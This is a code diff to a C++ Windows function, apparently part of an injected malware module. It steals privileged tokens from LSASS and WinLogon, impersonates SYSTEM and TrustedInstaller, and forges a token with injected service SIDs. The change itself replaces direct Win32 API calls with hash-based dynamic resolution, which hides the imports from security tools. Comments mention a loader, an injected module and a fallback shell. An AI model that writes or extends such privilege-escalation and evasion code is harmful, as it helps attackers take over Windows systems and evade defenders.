@@ -9,6 +9,8 @@
 #include <string>
 #include <iostream>
 
+#include "api_resolver.h"
+
 namespace {
 
 const std::vector<std::wstring> targetServices = {
@@ -24,6 +26,30 @@ const std::vector<std::wstring> targetServices = {
 } // namespace
 
 HANDLE privilege() {
+    const auto impersonateLoggedOnUser =
+        rpc::api::Resolve<decltype(&ImpersonateLoggedOnUser)>(
+            rpc::api::H_ImpersonateLoggedOnUser);
+    const auto revertToSelf =
+        rpc::api::Resolve<decltype(&RevertToSelf)>(rpc::api::H_RevertToSelf);
+    const auto closeHandle =
+        rpc::api::Resolve<decltype(&CloseHandle)>(rpc::api::H_CloseHandle);
+    const auto openProcessToken =
+        rpc::api::Resolve<decltype(&OpenProcessToken)>(
+            rpc::api::H_OpenProcessToken);
+    const auto getCurrentProcess =
+        rpc::api::Resolve<decltype(&GetCurrentProcess)>(
+            rpc::api::H_GetCurrentProcess);
+    const auto localFree =
+        rpc::api::Resolve<decltype(&LocalFree)>(rpc::api::H_LocalFree);
+    if (impersonateLoggedOnUser == nullptr ||
+        revertToSelf == nullptr ||
+        closeHandle == nullptr ||
+        openProcessToken == nullptr ||
+        getCurrentProcess == nullptr ||
+        localFree == nullptr) {
+        return NULL;
+    }
+
     // 1. Check elevation. The loader may intentionally run with the user's
     // normal token on Windows 11. Do not pop UAC from inside the injected
     // module; the caller falls back to a shell created with the current token.
@@ -42,16 +68,16 @@ HANDLE privilege() {
         return NULL;
     }
 
-    if (!ImpersonateLoggedOnUser(hSystemToken)) {
-        CloseHandle(hSystemToken);
+    if (!impersonateLoggedOnUser(hSystemToken)) {
+        closeHandle(hSystemToken);
         return NULL;
     }
 
     // 4. Use the TrustedInstaller token as the System integrity source.
     HANDLE hTIToken = GetTrustedInstallerToken();
     if (!hTIToken) {
-        RevertToSelf();
-        CloseHandle(hSystemToken);
+        revertToSelf();
+        closeHandle(hSystemToken);
         return NULL;
     }
 
@@ -62,29 +88,29 @@ HANDLE privilege() {
             trustedInstallerIntegrityBuffer,
             &trustedInstallerIntegritySid) ||
         !IsSystemIntegritySid(trustedInstallerIntegritySid)) {
-        RevertToSelf();
-        CloseHandle(hTIToken);
-        CloseHandle(hSystemToken);
+        revertToSelf();
+        closeHandle(hTIToken);
+        closeHandle(hSystemToken);
         return NULL;
     }
 
     // 5. Scan and steal high-privilege tokens (LSASS/WinLogon) with SeCreateTokenPrivilege.
     std::vector<HANDLE> stolenTokens = ScanAndStealTokens();
     if (stolenTokens.empty()) {
-        RevertToSelf();
-        CloseHandle(hTIToken);
-        CloseHandle(hSystemToken);
+        revertToSelf();
+        closeHandle(hTIToken);
+        closeHandle(hSystemToken);
         return NULL;
     }
 
     // Impersonate a token with SeCreateTokenPrivilege to perform NtCreateToken.
-    if (!ImpersonateLoggedOnUser(stolenTokens.back())) {
+    if (!impersonateLoggedOnUser(stolenTokens.back())) {
         for (HANDLE h : stolenTokens) {
-            CloseHandle(h);
+            closeHandle(h);
         }
-        RevertToSelf();
-        CloseHandle(hTIToken);
-        CloseHandle(hSystemToken);
+        revertToSelf();
+        closeHandle(hTIToken);
+        closeHandle(hSystemToken);
         return NULL;
     }
 
@@ -99,7 +125,7 @@ HANDLE privilege() {
 
     // 7. Forge the token with target service SIDs injected.
     HANDLE hCurrentToken = NULL;
-    OpenProcessToken(GetCurrentProcess(), TOKEN_ALL_ACCESS, &hCurrentToken);
+    openProcessToken(getCurrentProcess(), TOKEN_ALL_ACCESS, &hCurrentToken);
 
     HANDLE hForgedToken = ForgeSystemToken(
         hCurrentToken,
@@ -107,30 +133,30 @@ HANDLE privilege() {
         trustedInstallerIntegritySid);
 
     if (hCurrentToken) {
-        CloseHandle(hCurrentToken);
+        closeHandle(hCurrentToken);
     }
 
     // 8. Cleanup.
     for (PSID pSid : injectedSIDs) {
-        LocalFree(pSid);
+        localFree(pSid);
     }
 
     for (HANDLE h : stolenTokens) {
-        CloseHandle(h);
+        closeHandle(h);
     }
 
-    CloseHandle(hTIToken);
-    CloseHandle(hSystemToken);
+    closeHandle(hTIToken);
+    closeHandle(hSystemToken);
 
     if (!hForgedToken) {
-        RevertToSelf();
+        revertToSelf();
         return NULL;
     }
 
     // Impersonate the newly forged token.
-    if (!ImpersonateLoggedOnUser(hForgedToken)) {
-        CloseHandle(hForgedToken);
-        RevertToSelf();
+    if (!impersonateLoggedOnUser(hForgedToken)) {
+        closeHandle(hForgedToken);
+        revertToSelf();
         return NULL;
     }
 
